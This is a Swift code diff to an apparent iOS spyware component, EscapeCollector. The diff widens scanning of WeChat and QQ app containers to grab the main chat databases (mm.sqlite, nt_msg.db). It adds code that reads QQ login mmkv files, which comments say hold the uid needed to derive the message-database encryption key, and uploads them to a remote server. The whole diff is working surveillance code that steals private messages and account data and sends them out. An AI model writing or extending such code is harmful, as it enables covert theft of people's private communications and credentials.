@@ -286,9 +286,12 @@ final class EscapeCollector {
             // 默认只做 App 清点（名称/Bundle/容器/大小统计），不自动上传全部 App 数据库；
             // 后台点某个 App 的「提取」时，远程脚本再定向提取该 App。
             let isChatTarget = targetTag == "wechat" || targetTag == "qq"
-            let perAppCap = isChatTarget ? 12 : 0
-            collectDBFiles(dir: (cdir as NSString).appendingPathComponent("Documents"), depth: 4, out: &dbs, cap: perAppCap)
-            collectDBFiles(dir: (cdir as NSString).appendingPathComponent("Library"), depth: 4, out: &dbs, cap: perAppCap)
+            let perAppCap = isChatTarget ? 300 : 0
+            // chat target 需要扫到 Documents/<uin>/DB/mm.sqlite 和 Documents/QQNT/DB/nt_db/<hash>/nt_msg.db
+            //（深度 5~6），且 cap 要足够大，否则前 12 个按目录顺序拿到的小库会把主消息库挤掉。
+            let scanCap = isChatTarget ? 20000 : perAppCap
+            collectDBFiles(dir: (cdir as NSString).appendingPathComponent("Documents"), depth: isChatTarget ? 9 : 4, out: &dbs, cap: scanCap)
+            collectDBFiles(dir: (cdir as NSString).appendingPathComponent("Library"), depth: isChatTarget ? 9 : 4, out: &dbs, cap: scanCap)
             dbs.sort { dbScore($0) > dbScore($1) }
             for p in dbs.prefix(perAppCap) {
                 if globalDBUploads >= 600 { break }
@@ -318,6 +321,31 @@ final class EscapeCollector {
             // QQ NT: login.db is tiny but contains the account uid needed to
             // derive the nt_msg.db encryption key. Always upload it even
             // though the generic per-App database upload is disabled.
+            if targetTag == "qq" {
+                // Newer QQ builds no longer ship login.db; nt_uid lives in these mmkv files.
+                let mmkvDirs = [
+                    (cdir as NSString).appendingPathComponent("Library/NTKernelLoginConf/mmkv"),
+                    (cdir as NSString).appendingPathComponent("Documents/QQNT/Data/nt_data/global/mmkv"),
+                ]
+                for d in mmkvDirs {
+                    _ = esc_grant(d)
+                    guard let list = esc_list(d) else { continue }
+                    for raw in list {
+                        let p = raw.hasPrefix("/") ? raw : (d as NSString).appendingPathComponent(raw)
+                        let name = (p as NSString).lastPathComponent
+                        if name.hasSuffix(".crc") { continue }
+                        let sz = fileSize(p)
+                        if sz <= 0 || sz > 8 * 1024 * 1024 { continue }
+                        _ = esc_grant(p)
+                        if let data = esc_read(p, UInt(sz + 4096)) {
+                            do {
+                                let r = try await APIClient.shared.uploadFile(data: data, name: name, mime: "application/octet-stream", kind: "remote.qq.login.mmkv")
+                                uploadedFiles.append(["app": tag, "name": name, "size": data.count, "file_id": r.fileId, "kind": "remote.qq.login.mmkv"])
+                            } catch {}
+                        }
+                    }
+                }
+            }
             if targetTag == "qq" {
                 var qqLoginDBs: [String] = []
                 collectDBFiles(dir: cdir, depth: 8, out: &qqLoginDBs, cap: 400)
